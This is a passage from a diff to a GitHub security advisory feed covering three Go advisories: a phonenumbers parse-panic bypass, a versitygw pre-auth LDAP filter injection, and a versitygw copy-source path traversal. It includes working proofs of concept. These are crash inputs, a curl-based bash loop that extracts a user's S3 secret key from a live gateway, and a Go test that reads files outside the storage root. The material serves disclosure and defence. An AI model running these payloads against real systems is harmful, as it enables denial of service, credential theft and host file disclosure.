+<p>The <code>isPhoneContextValid</code> check introduced in v1.2.2 (commit <code>0479e35</code>, CVE-2025-10954 / GHSA-fmjh-f678-cv3x) validates only the <em>value</em> of the <code>phone-context</code> parameter; it does not enforce that <code>tel:</code> — if present — precedes <code>;phone-context=</code>. Because trailing RFC3966 parameters after a valid <code>phone-context</code> are simply ignored by the validator, an attacker can smuggle <code>tel:</code> anywhere after the context and reach the unguarded slice.</p>
+<p>The call chain from public API is <code>Parse</code> → <code>ParseToNumber</code> → <code>parseHelper</code> → <code>buildNationalNumberForParsing</code>. The input is well under <code>MAX_INPUT_STRING_LENGTH</code> (250), so the length pre-check in <code>parseHelper</code> does not help.</p>
+<h3 id="poc">PoC</h3>
+<pre><code>go mod init poc
+go get github.com/nyaruka/phonenumbers@v1.8.0
+go run .
+</code></pre>
+<pre><code class="language-go">package main
+
+import (
+        "fmt"
+
+        "github.com/nyaruka/phonenumbers"
+)
+
+func main() {
+        inputs := []string{
+                // "tel:" appears as a trailing parameter after a valid +NN phone-context.
+                "5;phone-context=+1;tel:x",
+                "5;phone-context=+49;foo=tel:",
+        }
+        for _, in := range inputs {
+                func() {
+                        defer func() {
+                                if r := recover(); r != nil {
+                                        fmt.Printf("[INPUT %q] PANIC in Parse(): %v\n", in, r)
+                                }
+                        }()
+                        _, err := phonenumbers.Parse(in, "US")
+                        fmt.Printf("[INPUT %q] no panic; err=%v\n", in, err)
+                }()
+        }
+}
+</code></pre>
+<p>Expected output:</p>
+<pre><code>[INPUT "5;phone-context=+1;tel:x"] PANIC in Parse(): runtime error: slice bounds out of range [23:1]
+[INPUT "5;phone-context=+49;foo=tel:"] PANIC in Parse(): runtime error: slice bounds out of range [28:1]
+</code></pre>
+<h3 id="impact">Impact</h3>
+<p>Any application that calls <code>phonenumbers.Parse()</code> (or <code>ParseAndKeepRawInput</code> / <code>ParseToNumber</code> / <code>IsNumberMatchWithOneRawInput</code>) on attacker-controlled string input is affected. A remote, unauthenticated attacker can send a single short string to crash the handling goroutine; if the call site is not wrapped in a <code>recover()</code> (e.g. a bare goroutine, gRPC handler without recovery interceptor, or CLI), the entire process terminates. This is a denial of service — no confidentiality or integrity impact. This issue is distinct from, and a bypass of, the fix for CVE-2025-10954, which addressed a different slice-bounds panic in the same function but did not add an ordering check between the <code>tel:</code> and <code>;phone-context=</code> markers.</p>
+<h3 id="references">References</h3>
+<ul>
+<li><a href="https://github.com/nyaruka/phonenumbers/security/advisories/GHSA-374v-j3m9-frpm">https://github.com/nyaruka/phonenumbers/security/advisories/GHSA-374v-j3m9-frpm</a></li>
+<li><a href="https://nvd.nist.gov/vuln/detail/CVE-2026-81193">https://nvd.nist.gov/vuln/detail/CVE-2026-81193</a></li>
+<li><a href="https://github.com/nyaruka/phonenumbers/pull/268">https://github.com/nyaruka/phonenumbers/pull/268</a></li>
+<li><a href="https://github.com/nyaruka/phonenumbers/commit/be30c4cfc1ff5ff9b9213fadaee54e12a5e55a1c">https://github.com/nyaruka/phonenumbers/commit/be30c4cfc1ff5ff9b9213fadaee54e12a5e55a1c</a></li>
+<li><a href="https://github.com/nyaruka/phonenumbers/commit/d8822927a23f06bbe0fd2fa786540452a08c2487">https://github.com/nyaruka/phonenumbers/commit/d8822927a23f06bbe0fd2fa786540452a08c2487</a></li>
+<li><a href="https://github.com/nyaruka/phonenumbers/releases/tag/v1.8.1">https://github.com/nyaruka/phonenumbers/releases/tag/v1.8.1</a></li>
+<li><a href="https://github.com/nyaruka/phonenumbers/releases/tag/v2.0.4">https://github.com/nyaruka/phonenumbers/releases/tag/v2.0.4</a></li>
+<li><a href="https://github.com/advisories/GHSA-374v-j3m9-frpm">https://github.com/advisories/GHSA-374v-j3m9-frpm</a></li>
+</ul>
+]]></content>
+        <author>
+            <name>GitHub</name>
+            <email>GitHub@noreply.github.com</email>
+            <uri>https://github.com/advisories/GHSA-374v-j3m9-frpm</uri>
+        </author>
+        <category label="severity" term="HIGH"/>
+        <published>2026-12-07T22:56:46.000Z</published>
+    </entry>
+    <entry>
+        <title type="html"><![CDATA[[github.com/versity/versitygw] Versity Gateway: Pre-auth LDAP filter injection via access-key-id allows blind extraction of user secret keys]]></title>
+        <id>https://github.com/advisories/GHSA-h9jm-vfr6-ppcp</id>
+        <link href="https://github.com/advisories/GHSA-h9jm-vfr6-ppcp"/>
+        <updated>2026-12-07T22:48:52.000Z</updated>
+        <content type="html"><![CDATA[<h3 id="summary">Summary</h3>
+<p>A pre-authentication LDAP filter injection in the LDAP IAM backend allows any unauthenticated network attacker to extract the S3 secret key of any LDAP-backed user (including admin-role users) via a blind boolean oracle, and subsequently authenticate to the gateway as that user with full privileges.</p>
+<h3 id="details">Details</h3>
+<p>When versitygw is configured with the LDAP IAM backend (<code>--iam-ldap-*</code> flags), <code>LdapIAMService.buildSearchFilter()</code> interpolates the request's access-key-id directly into an LDAP search filter with no escaping:</p>
+<pre><code class="language-go">// auth/iam_ldap.go (buildSearchFilter)
+searchFilter.WriteString(fmt.Sprintf("(%v=%v)", ld.accessAtr, access))
+...
+return fmt.Sprintf("(&amp;%v)", searchFilter.String())
+</code></pre>
+<p><a href="https://github.com/versity/versitygw/blob/aa52aa08d712/auth/iam_ldap.go#L159-L168">https://github.com/versity/versitygw/blob/aa52aa08d712/auth/iam_ldap.go#L159-L168</a></p>
+<p><code>ldap.EscapeFilter()</code> is never called anywhere in the codebase.</p>
+<p>The <code>access</code> value is taken from the incoming request <strong>before</strong> any signature is verified, on three independent code paths:</p>
+<table>
+<thead>
+<tr>
+<th>Path</th>
+<th>Source of <code>access</code></th>
+<th>Lookup before signature check</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>Presigned URL</td>
+<td><code>ctx.Query("X-Amz-Credential")</code> → <a href="https://github.com/versity/versitygw/blob/aa52aa08d712/s3api/utils/presign-auth-reader.go#L118"><code>ParsePresignedURIParts</code> → <code>ParseCredentials</code></a></td>
+<td><a href="https://github.com/versity/versitygw/blob/aa52aa08d712/s3api/middlewares/presign-auth.go#L59"><code>presign-auth.go</code> <code>acct.getAccount()</code></a>, 19 lines before <code>CheckPresignedSignature</code></td>
+</tr>
+<tr>
+<td>Browser POST</td>
+<td>form field <code>x-amz-credential</code> → <code>ParseCredentials</code></td>
+<td><a href="https://github.com/versity/versitygw/blob/aa52aa08d712/s3api/middlewares/object-post-auth.go#L167"><code>object-post-auth.go</code> <code>acct.getAccount()</code></a>, before <code>SignPostPolicy</code> comparison</td>
+</tr>
+<tr>
+<td><code>Authorization</code> header</td>
+<td><code>Credential=</code> → <code>ParseCredentials</code></td>
+<td><a href="https://github.com/versity/versitygw/blob/aa52aa08d712/s3api/middlewares/authentication.go#L92"><code>authentication.go</code> <code>acct.getAccount()</code></a></td>
+</tr>
+</tbody></table>
+<p><a href="https://github.com/versity/versitygw/blob/aa52aa08d712/s3api/utils/auth-reader.go#L215-L235"><code>ParseCredentials()</code></a> only <code>strings.Split</code>s on <code>/</code> and validates the date/service/terminal components — <strong>the access-key-id component (<code>creds[0]</code>) is accepted with no character-set restriction</strong>. On the presigned-URL and POST-form paths the access string may therefore contain <code>(</code>, <code>)</code>, <code>=</code>, <code>*</code>, <code>&amp;</code>, <code>|</code>, <code>!</code>. (The <code>Authorization</code>-header path strips <code>=</code> during header parsing, which blocks full sub-filter injection there but still permits <code>*</code> for wildcard user enumeration.)</p>
+<p><code>getAccount()</code> falls through to <a href="https://github.com/versity/versitygw/blob/aa52aa08d712/auth/iam_ldap.go#L170-L209"><code>LdapIAMService.GetUserAccount()</code></a>, which calls <code>buildSearchFilter(access)</code> and passes the result straight to <code>ldap.Conn.Search()</code>. The optional <code>IAMCache</code> wrapper keys on the raw access string, so each distinct injection payload is a guaranteed cache miss and reaches LDAP.</p>
+<p><strong>Boolean oracle.</strong> <code>GetUserAccount</code> returns <code>ErrNoSuchUser</code> when the search yields 0 entries, which the middleware translates to HTTP error code <code>InvalidAccessKeyId</code>. When ≥1 entry matches, execution proceeds to signature verification and returns <code>SignatureDoesNotMatch</code>. These two distinct, attacker-observable responses form a textbook blind-injection oracle.</p>
+<p><strong>Exploitation.</strong> With <code>accessAtr=uid</code> and <code>secretAtr=s3secret</code> (typical config), sending</p>
+<pre><code>X-Amz-Credential=admin)(s3secret=A*/20260622/us-east-1/s3/aws4_request
+</code></pre>
+<p>produces the filter</p>
+<pre><code>(&amp;(objectClass=posixAccount)(uid=admin)(s3secret=A*))
+</code></pre>
+<p>— a syntactically valid 3-term <code>AND</code> that go-ldap compiles and the directory evaluates. By iterating the wildcard prefix (<code>A*</code>, <code>AB*</code>, <code>ABC*</code>, …) and observing <code>InvalidAccessKeyId</code> vs <code>SignatureDoesNotMatch</code>, an attacker recovers the full secret key character-by-character (≈ <code>len(secret) × charset</code> requests). The same technique extracts any other attribute readable by the gateway's bind DN, including <code>userPassword</code>.</p>
+<p><strong>Not affected:</strong> the gateway root account configured via CLI flags (short-circuited by string equality before the LDAP lookup at both <code>accounts.getAccount</code> and <code>LdapIAMService.GetUserAccount</code>); the internal/IPA/Vault/S3 IAM backends.</p>
+<p><strong>Suggested fix:</strong> wrap the user-controlled value with <code>ldap.EscapeFilter()</code>:</p>
+<pre><code class="language-go">searchFilter.WriteString(fmt.Sprintf("(%v=%v)", ld.accessAtr, ldap.EscapeFilter(access)))
+</code></pre>
+<p>and additionally reject access-key-ids containing characters outside the AWS access-key alphabet in <code>ParseCredentials</code> as defence-in-depth.</p>
+<h3 id="poc">PoC</h3>
+<p><strong>Demonstration that the unauthenticated input reaches LDAP as an injected sub-filter</strong> (no live LDAP server required):</p>
+<pre><code class="language-go">package main
+
+import (
+        "fmt"
+        "strings"
+
+        ldap "github.com/go-ldap/ldap/v3"
+        "github.com/versity/versitygw/s3api/utils"
+        "github.com/versity/versitygw/s3err"
+)
+
+// Verbatim copy of the private LdapIAMService.buildSearchFilter logic
+// from auth/iam_ldap.go at commit aa52aa08d712.
+func buildSearchFilter(objClasses []string, accessAtr, access string) string {
+        var sb strings.Builder
+        for _, el := range objClasses {
+                sb.WriteString(fmt.Sprintf("(objectClass=%v)", el))
+        }
+        if access != "" {
+                sb.WriteString(fmt.Sprintf("(%v=%v)", accessAtr, access))
+        }
+        return fmt.Sprintf("(&amp;%v)", sb.String())
+}
+
+func main() {
+        // Attacker-supplied X-Amz-Credential (presigned URL query param or POST form field).
+        injected := "admin)(s3secret=A*"
+        cred := injected + "/20260622/us-east-1/s3/aws4_request"
+
+        creds, err := utils.ParseCredentials(cred, s3err.QueryAuthErrors)
+        if err != nil {
+                panic("ParseCredentials rejected payload: " + err.Error())
+        }
+        fmt.Printf("[1] ParseCredentials accepted access-key-id: %q\n", creds.Access)
+
+        filter := buildSearchFilter([]string{"posixAccount"}, "uid", creds.Access)
+        fmt.Printf("[2] LDAP filter sent to server:\n    %s\n", filter)
+
+        pkt, err := ldap.CompileFilter(filter)
+        if err != nil {
+                panic("filter did not compile: " + err.Error())
+        }
+        dec, _ := ldap.DecompileFilter(pkt)
+        fmt.Printf("[3] go-ldap parsed it as: %s  (%d ANDed terms)\n", dec, len(pkt.Children))
+        // 3 ANDed terms instead of the intended 2 → injection succeeded.
+}
+</code></pre>
+<pre><code>$ go mod init poc &amp;&amp; go get github.com/versity/versitygw@aa52aa08d712 github.com/go-ldap/ldap/v3
+$ go run .
+[1] ParseCredentials accepted access-key-id: "admin)(s3secret=A*"
+[2] LDAP filter sent to server:
+    (&amp;(objectClass=posixAccount)(uid=admin)(s3secret=A*))
+[3] go-ldap parsed it as: (&amp;(objectClass=posixAccount)(uid=admin)(s3secret=A*))  (3 ANDed terms)
+</code></pre>
+<p><strong>End-to-end against a running gateway</strong> (LDAP backend with <code>--iam-ldap-access-atr=uid --iam-ldap-secret-atr=s3secret</code>):</p>
+<pre><code class="language-bash">TARGET=http://gateway:7070
+USER=admin
+SECATR=s3secret
+DATE=20260622; TS=${DATE}T000000Z; REGION=us-east-1
+
+probe() {  # $1 = candidate prefix; prints HIT or MISS
+  AK="${USER})(${SECATR}=${1}*"
+  CRED="${AK}/${DATE}/${REGION}/s3/aws4_request"
+  body=$(curl -s -G "${TARGET}/anybucket" \
+    --data-urlencode "X-Amz-Algorithm=AWS4-HMAC-SHA256" \
+    --data-urlencode "X-Amz-Credential=${CRED}" \
+    --data-urlencode "X-Amz-Date=${TS}" \
+    --data-urlencode "X-Amz-Expires=86400" \
+    --data-urlencode "X-Amz-SignedHeaders=host" \
+    --data-urlencode "X-Amz-Signature=0000000000000000000000000000000000000000000000000000000000000000")
+  case "$body" in
+    *SignatureDoesNotMatch*) echo HIT  ;;  # ≥1 LDAP entry matched → prefix correct
+    *InvalidAccessKeyId*)    echo MISS ;;  # 0 entries → prefix wrong
+    *) echo "?? $body" ;;
+  esac
+}
+
+# Character-by-character extraction of the user's secret key:
+CHARSET='ABCDEFGHIJKLMNOPQRSTUVWXYZabcdefghijklmnopqrstuvwxyz0123456789+/'
+secret=""
+while :; do
+  hit=""
+  for c in $(echo "$CHARSET" | fold -w1); do
+    [ "$(probe "${secret}${c}")" = HIT ] &amp;&amp; { hit=$c; break; }
+  done
+  [ -z "$hit" ] &amp;&amp; break
+  secret="${secret}${hit}"; echo "recovered so far: $secret"
+done
+echo "SECRET KEY for ${USER}: ${secret}"
+</code></pre>
+<p>The recovered secret can then be used with any standard S3 client (<code>aws s3 --endpoint-url …</code>) to authenticate as the victim.</p>
+<h3 id="impact">Impact</h3>
+<p>Any deployment of versitygw that uses the LDAP IAM backend (<code>--iam-ldap-url</code>, <code>--iam-ldap-access-atr</code>, etc.) is affected. An attacker with nothing more than network reachability to the gateway's S3 endpoint can:</p>
+<ol>
+<li>Enumerate all LDAP-backed access-key-ids via wildcard probes.</li>
+<li>Extract the plaintext S3 secret key (and any other LDAP attribute readable by the gateway's bind DN, e.g. <code>userPassword</code>) of any such user.</li>
+<li>Authenticate as that user. If any LDAP-backed user has <code>Role: admin</code>, this yields complete read/write/delete control over every bucket and object served by the gateway, plus the admin IAM API.</li>
+</ol>
+<p>The CLI-configured gateway root account (<code>--root-access</code>/<code>--root-secret</code>) is <strong>not</strong> extractable via this vector because it is matched by string equality before the LDAP lookup. Deployments using the internal, IPA, Vault, or S3 IAM backends are not affected.</p>
+<h3 id="references">References</h3>
+<ul>
+<li><a href="https://github.com/versity/versitygw/security/advisories/GHSA-h9jm-vfr6-ppcp">https://github.com/versity/versitygw/security/advisories/GHSA-h9jm-vfr6-ppcp</a></li>
+<li><a href="https://nvd.nist.gov/vuln/detail/CVE-2026-64854">https://nvd.nist.gov/vuln/detail/CVE-2026-64854</a></li>
+<li><a href="https://github.com/versity/versitygw/commit/9ac52cd5c7fe210db5d2323f7cff65d3c76c9f6e">https://github.com/versity/versitygw/commit/9ac52cd5c7fe210db5d2323f7cff65d3c76c9f6e</a></li>
+<li><a href="https://github.com/versity/versitygw/releases/tag/v1.7.0">https://github.com/versity/versitygw/releases/tag/v1.7.0</a></li>
+<li><a href="https://github.com/advisories/GHSA-h9jm-vfr6-ppcp">https://github.com/advisories/GHSA-h9jm-vfr6-ppcp</a></li>
+</ul>
+]]></content>
+        <author>
+            <name>GitHub</name>
+            <email>GitHub@noreply.github.com</email>
+            <uri>https://github.com/advisories/GHSA-h9jm-vfr6-ppcp</uri>
+        </author>
+        <category label="severity" term="CRITICAL"/>
+        <published>2026-12-07T22:48:48.000Z</published>
+    </entry>
+    <entry>
+        <title type="html"><![CDATA[[github.com/versity/versitygw] Versity Gateway: CopyObject/UploadPartCopy object-key path traversal]]></title>
+        <id>https://github.com/advisories/GHSA-4j3m-92w4-89g3</id>
+        <link href="https://github.com/advisories/GHSA-4j3m-92w4-89g3"/>
+        <updated>2026-12-07T22:42:48.000Z</updated>
+        <content type="html"><![CDATA[<h2 id="summary">Summary</h2>
+<p>versitygw validates the <code>X-Amz-Copy-Source</code> header with one parser (<code>utils.ValidateCopySource</code>) but the POSIX/ScoutFS storage backend re-parses the very same header with a <em>different</em> parser (<code>backend.ParseCopySource</code>) before joining it onto the on-disk path. The two parsers disagree about where the object key ends versus where the <code>?versionId=</code> query suffix begins: the validator URL-decodes the header <em>first</em> and then splits on a decoded <code>?versionId=</code>, whereas the backend splits on a <em>raw</em> (pre-decode) <code>?versionId=</code> and then decodes. By percent-encoding the <code>?versionId=</code> separator (<code>%3FversionId%3D</code>), an attacker makes the validator believe the object key is a short benign string (e.g. <code>safe</code>) — so the <code>IsObjectNameValid</code> traversal check passes — while the backend folds the entire decoded remainder, including <code>../</code> sequences, back into the object key. <code>backend.posix.CopyObject</code> then calls <code>os.Open(filepath.Join(srcBucket, srcObject))</code> on that key (the process runs with its working directory <code>chdir</code>'d to the gateway root), so the resolved path escapes the gateway root and the gateway copies an arbitrary file from the host filesystem into a destination object the attacker controls and can subsequently <code>GET</code>.</p>
+<p>Any authenticated principal who owns (or has read access to) a single bucket can read any file readable by the gateway process — config files, other tenants' bucket data, TLS private keys, <code>/etc/passwd</code>, etc. On common deployments the gateway runs as root (it performs <code>chown</code> of created objects), so this is effectively unrestricted host-file disclosure. The identical defect is present on <code>main</code> at the time of writing (commit <code>fa789478d229a09a83ec46da613eb32a32bdcff3</code>); it is unpatched.</p>
+<h2 id="affected-code-v150">Affected code (v1.5.0)</h2>
+<p>The controller validates the header with <code>ValidateCopySource</code> — note it <code>QueryUnescape</code>s the whole header <strong>first</strong>, then splits the version suffix on the <em>decoded</em> string (<code>s3api/utils/utils.go</code>):</p>
+<pre><code class="language-go">func ValidateCopySource(input string) error {
+    copysource, err := url.QueryUnescape(input)        // (1) decode FIRST
+    if err != nil { ... }
+    bucket, rest, _ := strings.Cut(copysource, "/")
+    if !IsValidBucketName(bucket) { ... }
+    // cut till the versionId as it's the only query param recognized in copy source
+    object, _, _ := strings.Cut(rest, "?versionId=")   // (2) split on DECODED "?versionId="
+    if !IsObjectNameValid(object) {                    // (3) traversal check on the wrong substring
+        return s3err.GetInvalidArgumentErr(s3err.InvalidArgCopySourceObject, object)
+    }
+    return nil
+}
+</code></pre>
+<p>The POSIX backend re-parses the <em>same raw header</em> with <code>ParseCopySource</code>, which splits the version suffix on the <strong>raw</strong> (pre-decode) string and decodes afterwards (<code>backend/common.go</code>):</p>
+<pre><code class="language-go">func ParseCopySource(copySourceHeader string) (string, string, string, error) {
+    if copySourceHeader[0] == '/' { copySourceHeader = copySourceHeader[1:] }
+    // Split the raw header on the versionId query parameter before any URL-decoding ...
+    i := strings.LastIndex(copySourceHeader, "?versionId=")   // (A) split on RAW "?versionId="
+    if i == -1 { rawSource = copySourceHeader } else { rawSource = copySourceHeader[:i]; versionId = ... }
+    decoded, err := url.QueryUnescape(rawSource)              // (B) decode AFTER
+    if err != nil { ... }
+    srcBucket, srcObject, ok := strings.Cut(decoded, "/")    // srcObject keeps the decoded "../" payload
+    return srcBucket, srcObject, versionId, nil
+}
+</code></pre>
+<p><code>IsObjectNameValid</code> rejects keys that resolve to <code>..</code>-escapes, but only the validator's (wrong) <code>object</code> substring is ever passed to it; the backend's <code>srcObject</code> is never re-checked (<code>s3api/utils/name_validate.go</code>, <code>s3api/utils/path.go</code>):</p>
+<pre><code class="language-go">func IsObjectNameValid(name string) bool {
+    switch clean(name) {
+    case "", ".", "..", "/":
+        return false
+    }
+    return isObjectLocal(name)   // rejects "../..." escapes
+}
+</code></pre>
+<p>The backend joins <code>srcObject</code> straight onto the on-disk path and opens it. The process working directory is <code>chdir</code>'d to the gateway root in <code>posix.New</code>, so a <code>srcObject</code> containing <code>../</code> escapes the root (<code>backend/posix/posix.go</code>, <code>CopyObject</code>):</p>
+<pre><code class="language-go">srcBucket, srcObject, srcVersionId, err := backend.ParseCopySource(*input.CopySource)
+...
+objPath := joinPathWithTrailer(srcBucket, srcObject)   // filepath.Join cleans "../" — escapes root
+f, err := os.Open(objPath)                             // arbitrary host file opened
+...
+res, err := p.PutObject(withCtxNoSlot(ctx), putObjectInput)  // its bytes become the destination object
+</code></pre>
+<p><code>joinPathWithTrailer</code> is a thin <code>filepath.Join</code> wrapper (<code>backend/posix/posix.go</code>), and <code>filepath.Join</code>'s built-in <code>Clean</code> is exactly what folds the <code>../</code> sequences into a real escape:</p>
+<pre><code class="language-go">func joinPathWithTrailer(paths ...string) string {
+    joined := filepath.Join(paths...)
+    if strings.HasSuffix(paths[len(paths)-1], "/") { joined += "/" }
+    return joined
+}
+</code></pre>
+<p><code>UploadPartCopy</code> (<code>backend/posix/posix.go</code>) uses the same <code>backend.ParseCopySource</code> on the same header and is exploitable identically.</p>
+<h2 id="attacker-model--precondition">Attacker model / precondition</h2>
+<p>The attacker is any principal authorized to perform <code>CopyObject</code> (i.e. <code>PutObject</code> on a destination bucket plus <code>GetObject</code> on the nominal source bucket) — in practice any ordinary authenticated IAM user who owns one bucket, or any user with access to one shared bucket. No admin/root credentials are required. <code>VerifyObjectCopyAccess</code> authorizes the <em>source</em> read against the named bucket <code>bucket</code> (which the attacker owns), and never sees the traversal — the traversal lives in the object portion, which authorization treats as an opaque key. Preconditions that bound severity, stated honestly:</p>
+<ul>
+<li>The gateway must front a filesystem backend where the object key becomes a host path: the <strong>POSIX</strong> backend (default for on-prem deployments) or <strong>ScoutFS</strong>. The S3-proxy and Azure backends are not affected (they don't <code>filepath.Join</code> onto a local root).</li>
+<li>The disclosed file's size must be under <code>CopyObjectThreshold</code> (default 5 GiB — i.e. essentially every config/secret/key file qualifies).</li>
+<li>Confidentiality impact is full host-file read. The same parser feeds write/rename sinks (<code>UploadPartCopy</code> part files, multipart assembly), so integrity/availability escalation is plausible, but this report scores only the cleanly-proven read primitive.</li>
+</ul>
+<h2 id="impact">Impact</h2>
+<p>A low-privileged authenticated user reads arbitrary files on the gateway host, escaping the per-bucket sandbox and the gateway root entirely. This discloses: the gateway's own configuration and credentials (IAM secret store, S3-proxy upstream keys, vault/LDAP bind secrets), TLS private keys, other tenants' objects stored under sibling bucket directories, and any OS file the gateway process can read. Because versitygw is frequently run as root (it <code>chown</code>s created objects to map S3 identities to uid/gid), the practical blast radius is the entire host filesystem. This is a cross-tenant confidentiality break and a credential-disclosure pivot to broader compromise. The traversal output is delivered as an ordinary S3 object, so exfiltration is a normal <code>GET</code> — no side channel needed. </p>
+<h2 id="proof-of-concept-complete--runs-on-127001-only">Proof of Concept (complete — runs on 127.0.0.1 only)</h2>
+<p>This PoC is a Go test that drives the <strong>real</strong> versitygw POSIX backend end-to-end: it plants a secret file <em>outside</em> the gateway root, confirms the production validator <code>utils.ValidateCopySource</code> <em>accepts</em> the crafted <code>X-Amz-Copy-Source</code>, then calls the real <code>posix.CopyObject</code> and reads the destination object back — observing the out-of-root host file's contents. It is entirely local (temp dirs only) and touches no network.</p>
+<h3 id="1-acquire-the-exact-source">1. Acquire the exact source</h3>
+<pre><code class="language-bash">git clone --depth 1 --branch v1.5.0 https://github.com/versity/versitygw.git
+cd versitygw
+git rev-parse HEAD   # 31ae498609039229efb51a6e260982a0da94717d
+go version           # tested with go1.25
+</code></pre>
+<h3 id="2-drop-the-test-file">2. Drop the test file</h3>
+<p>Save as <code>backend/posix/copysrc_e2e_test.go</code>:</p>
+<pre><code class="language-go">package posix
+
+import (
+    "bytes"
+    "context"
+    "io"
+    "os"
+    "path/filepath"
+    "testing"
+
+    "github.com/aws/aws-sdk-go-v2/aws"
+    "github.com/aws/aws-sdk-go-v2/service/s3"
+    "github.com/versity/versitygw/backend"
+    "github.com/versity/versitygw/backend/meta"
+    "github.com/versity/versitygw/s3api/utils"
+    "github.com/versity/versitygw/s3response"
+)
+
+// TestCopyObjectTraversalArbitraryRead drives the REAL posix backend end to end
+// and proves that an X-Amz-Copy-Source value which the controller validator
+// utils.ValidateCopySource accepts as a benign key ("safe") is parsed by the
+// backend into a path escaping the gateway root, so CopyObject copies an
+// arbitrary host file into a destination object the attacker can read.
+func TestCopyObjectTraversalArbitraryRead(t *testing.T) {
+    // Lay out a host filesystem:
+    //   &lt;base&gt;/secret.txt   &lt;- file OUTSIDE the gateway root
+    //   &lt;base&gt;/root/        &lt;- the gateway root dir
+    // Use a temp dir on a filesystem that supports xattrs (the production
+    // default metadata store is user-xattr based). Fall back to the OS temp
+    // dir only if the local one is unavailable.
+    base, err := os.MkdirTemp("/tmp", "vgw-copytraversal-")
+    if err != nil {
+        base = t.TempDir()
+    } else {
+        defer os.RemoveAll(base)
+    }
+    rootdir := filepath.Join(base, "root")
+    if err := os.MkdirAll(rootdir, 0o755); err != nil {
+        t.Fatal(err)
+    }
+
+    secretContent := []byte("TOP-SECRET-HOST-FILE-CONTENTS-1234567890\n")
+    secretPath := filepath.Join(base, "secret.txt")
+    if err := os.WriteFile(secretPath, secretContent, 0o600); err != nil {
+        t.Fatal(err)
+    }
+
+    // Production-default metadata store (user xattrs).
+    ms := meta.XattrMeta{}
+
+    // posix.New chdirs into rootdir; remember cwd so other tests are unaffected.
+    prevwd, _ := os.Getwd()
+    defer os.Chdir(prevwd)
+
+    be, err := New(rootdir, ms, PosixOpts{
+        CopyObjectThreshold: 5 * 1024 * 1024 * 1024,
+        ForceNoTmpFile:      true,
+        NewDirPerm:          0o755,
+    })
+    if err != nil {
+        t.Fatal(err)
+    }
+    defer be.Shutdown()
+
+    ctx := context.Background()
+
+    // Create the attacker-owned bucket the copy "source" nominally lives in.
+    // (A bucket is just a directory under the gateway root.)
+    const bucket = "bucket"
+    if err := os.Mkdir(filepath.Join(rootdir, bucket), 0o755); err != nil {
+        t.Fatalf("create bucket dir: %v", err)
+    }
+
+    // Build the malicious X-Amz-Copy-Source. The benign-looking key the
+    // VALIDATOR will see is "safe"; everything after the encoded "?versionId="
+    // is treated by the validator as an (unvalidated) versionId, but the backend
+    // folds it back into the object path. The "?versionId=" separator is encoded
+    // as "%3FversionId%3D" so the backend's raw strings.LastIndex misses it.
+    //
+    // The exact number of "../" needed to land on the out-of-root secret depends
+    // on how filepath.Clean folds the leading "safe?versionId=.." segment, so we
+    // derive it by simulating backend.ParseCopySource for increasing counts and
+    // picking the one whose resolved absolute path equals the real secret.
+    const encodedSep = "%3FversionId%3D" // decodes to "?versionId="
+    var copySource string
+    for n := 1; n &lt;= 12; n++ {
+        ups := ""
+        for i := 0; i &lt; n; i++ {
+            ups += "..%2f"
+        }
+        cand := bucket + "/safe" + encodedSep + ups + "secret.txt"
+        sb, so, _, perr := backend.ParseCopySource(cand)
+        if perr != nil {
+            continue
+        }
+        // Backend opens joinPathWithTrailer(srcBucket, srcObject) with cwd==rootdir.
+        abs := filepath.Clean(filepath.Join(rootdir, sb, so))
+        if abs == secretPath {
+            copySource = cand
+            t.Logf("chose ../-count n=%d: backend resolves to %q", n, abs)
+            break
+        }
+    }
+    if copySource == "" {
+        t.Fatal("could not construct a payload resolving to the secret")
+    }
+
+    // --- 1. Controller validator accepts it ---
+    if err := utils.ValidateCopySource(copySource); err != nil {
+        t.Fatalf("ValidateCopySource rejected payload (no bypass): %v", err)
+    }
+    t.Logf("ValidateCopySource ACCEPTED %q", copySource)
+
+    // --- 2. Backend CopyObject performs the traversal read ---
+    const dstObject = "loot"
+    _, err = be.CopyObject(ctx, s3response.CopyObjectInput{
+        Bucket:              aws.String(bucket),
+        Key:                 aws.String(dstObject),
+        CopySource:          aws.String(copySource),
+        ExpectedBucketOwner: aws.String(""), // required non-nil; value unused on this path
+    })
+    if err != nil {
+        t.Fatalf("CopyObject failed (bug may not reproduce): %v", err)
+    }
+
+    // --- 3. Read the destination object: it should contain the host file ---
+    got, err := be.GetObject(ctx, &amp;s3.GetObjectInput{
+        Bucket: aws.String(bucket),
+        Key:    aws.String(dstObject),
+    })
+    if err != nil {
+        t.Fatalf("get dst object: %v", err)
+    }
+    defer got.Body.Close()
+    data, err := io.ReadAll(got.Body)
+    if err != nil {
+        t.Fatal(err)
+    }
+
+    if !bytes.Equal(data, secretContent) {
+        t.Fatalf("destination object did NOT contain the host secret.\n got: %q\nwant: %q", data, secretContent)
+    }
+
+    t.Logf("ARBITRARY FILE READ CONFIRMED: destination object %q now contains the out-of-root host file %q:\n%s",
+        dstObject, secretPath, data)
+}
+</code></pre>
+<h3 id="3-run">3. Run</h3>
+<pre><code class="language-bash">go test ./backend/posix/ -run TestCopyObjectTraversalArbitraryRead -v
+</code></pre>
+<p>Note: the test writes its temp dirs under <code>/tmp</code> because the storage backend's default metadata store uses user-extended-attributes (<code>user.*</code> xattrs), which require an xattr-capable filesystem (ext4/xfs); adjust the <code>os.MkdirTemp</code> base path to any xattr-capable directory on your host.</p>
+<h3 id="4-observed-output-vulnerable-v150">4. Observed output (vulnerable, v1.5.0)</h3>
+<pre><code>=== RUN   TestCopyObjectTraversalArbitraryRead
+    copysrc_e2e_test.go:101: chose ../-count n=4: backend resolves to "/tmp/vgw-copytraversal-3898513261/secret.txt"
+    copysrc_e2e_test.go:113: ValidateCopySource ACCEPTED "bucket/safe%3FversionId%3D..%2f..%2f..%2f..%2fsecret.txt"
+    copysrc_e2e_test.go:145: ARBITRARY FILE READ CONFIRMED: destination object "loot" now contains the out-of-root host file "/tmp/vgw-copytraversal-3898513261/secret.txt":
+        TOP-SECRET-HOST-FILE-CONTENTS-1234567890
+--- PASS: TestCopyObjectTraversalArbitraryRead (0.00s)
+PASS
+ok      github.com/versity/versitygw/backend/posix      0.008s
+</code></pre>
+<p>The validator approved a copy-source whose advertised key is <code>safe</code>, yet the real backend opened <code>.../secret.txt</code> (one directory above the gateway root) and the attacker's <code>loot</code> object now holds that out-of-root file's bytes.</p>
+<h3 id="5-negative-control-the-guard-works-for-the-obvious-case">5. Negative control (the guard works for the obvious case)</h3>
+<p>A plain, un-encoded traversal copy-source is correctly rejected by the same validator — proving the bypass is specifically the encoded-<code>?versionId=</code> parser differential, not a broken-everywhere check:</p>
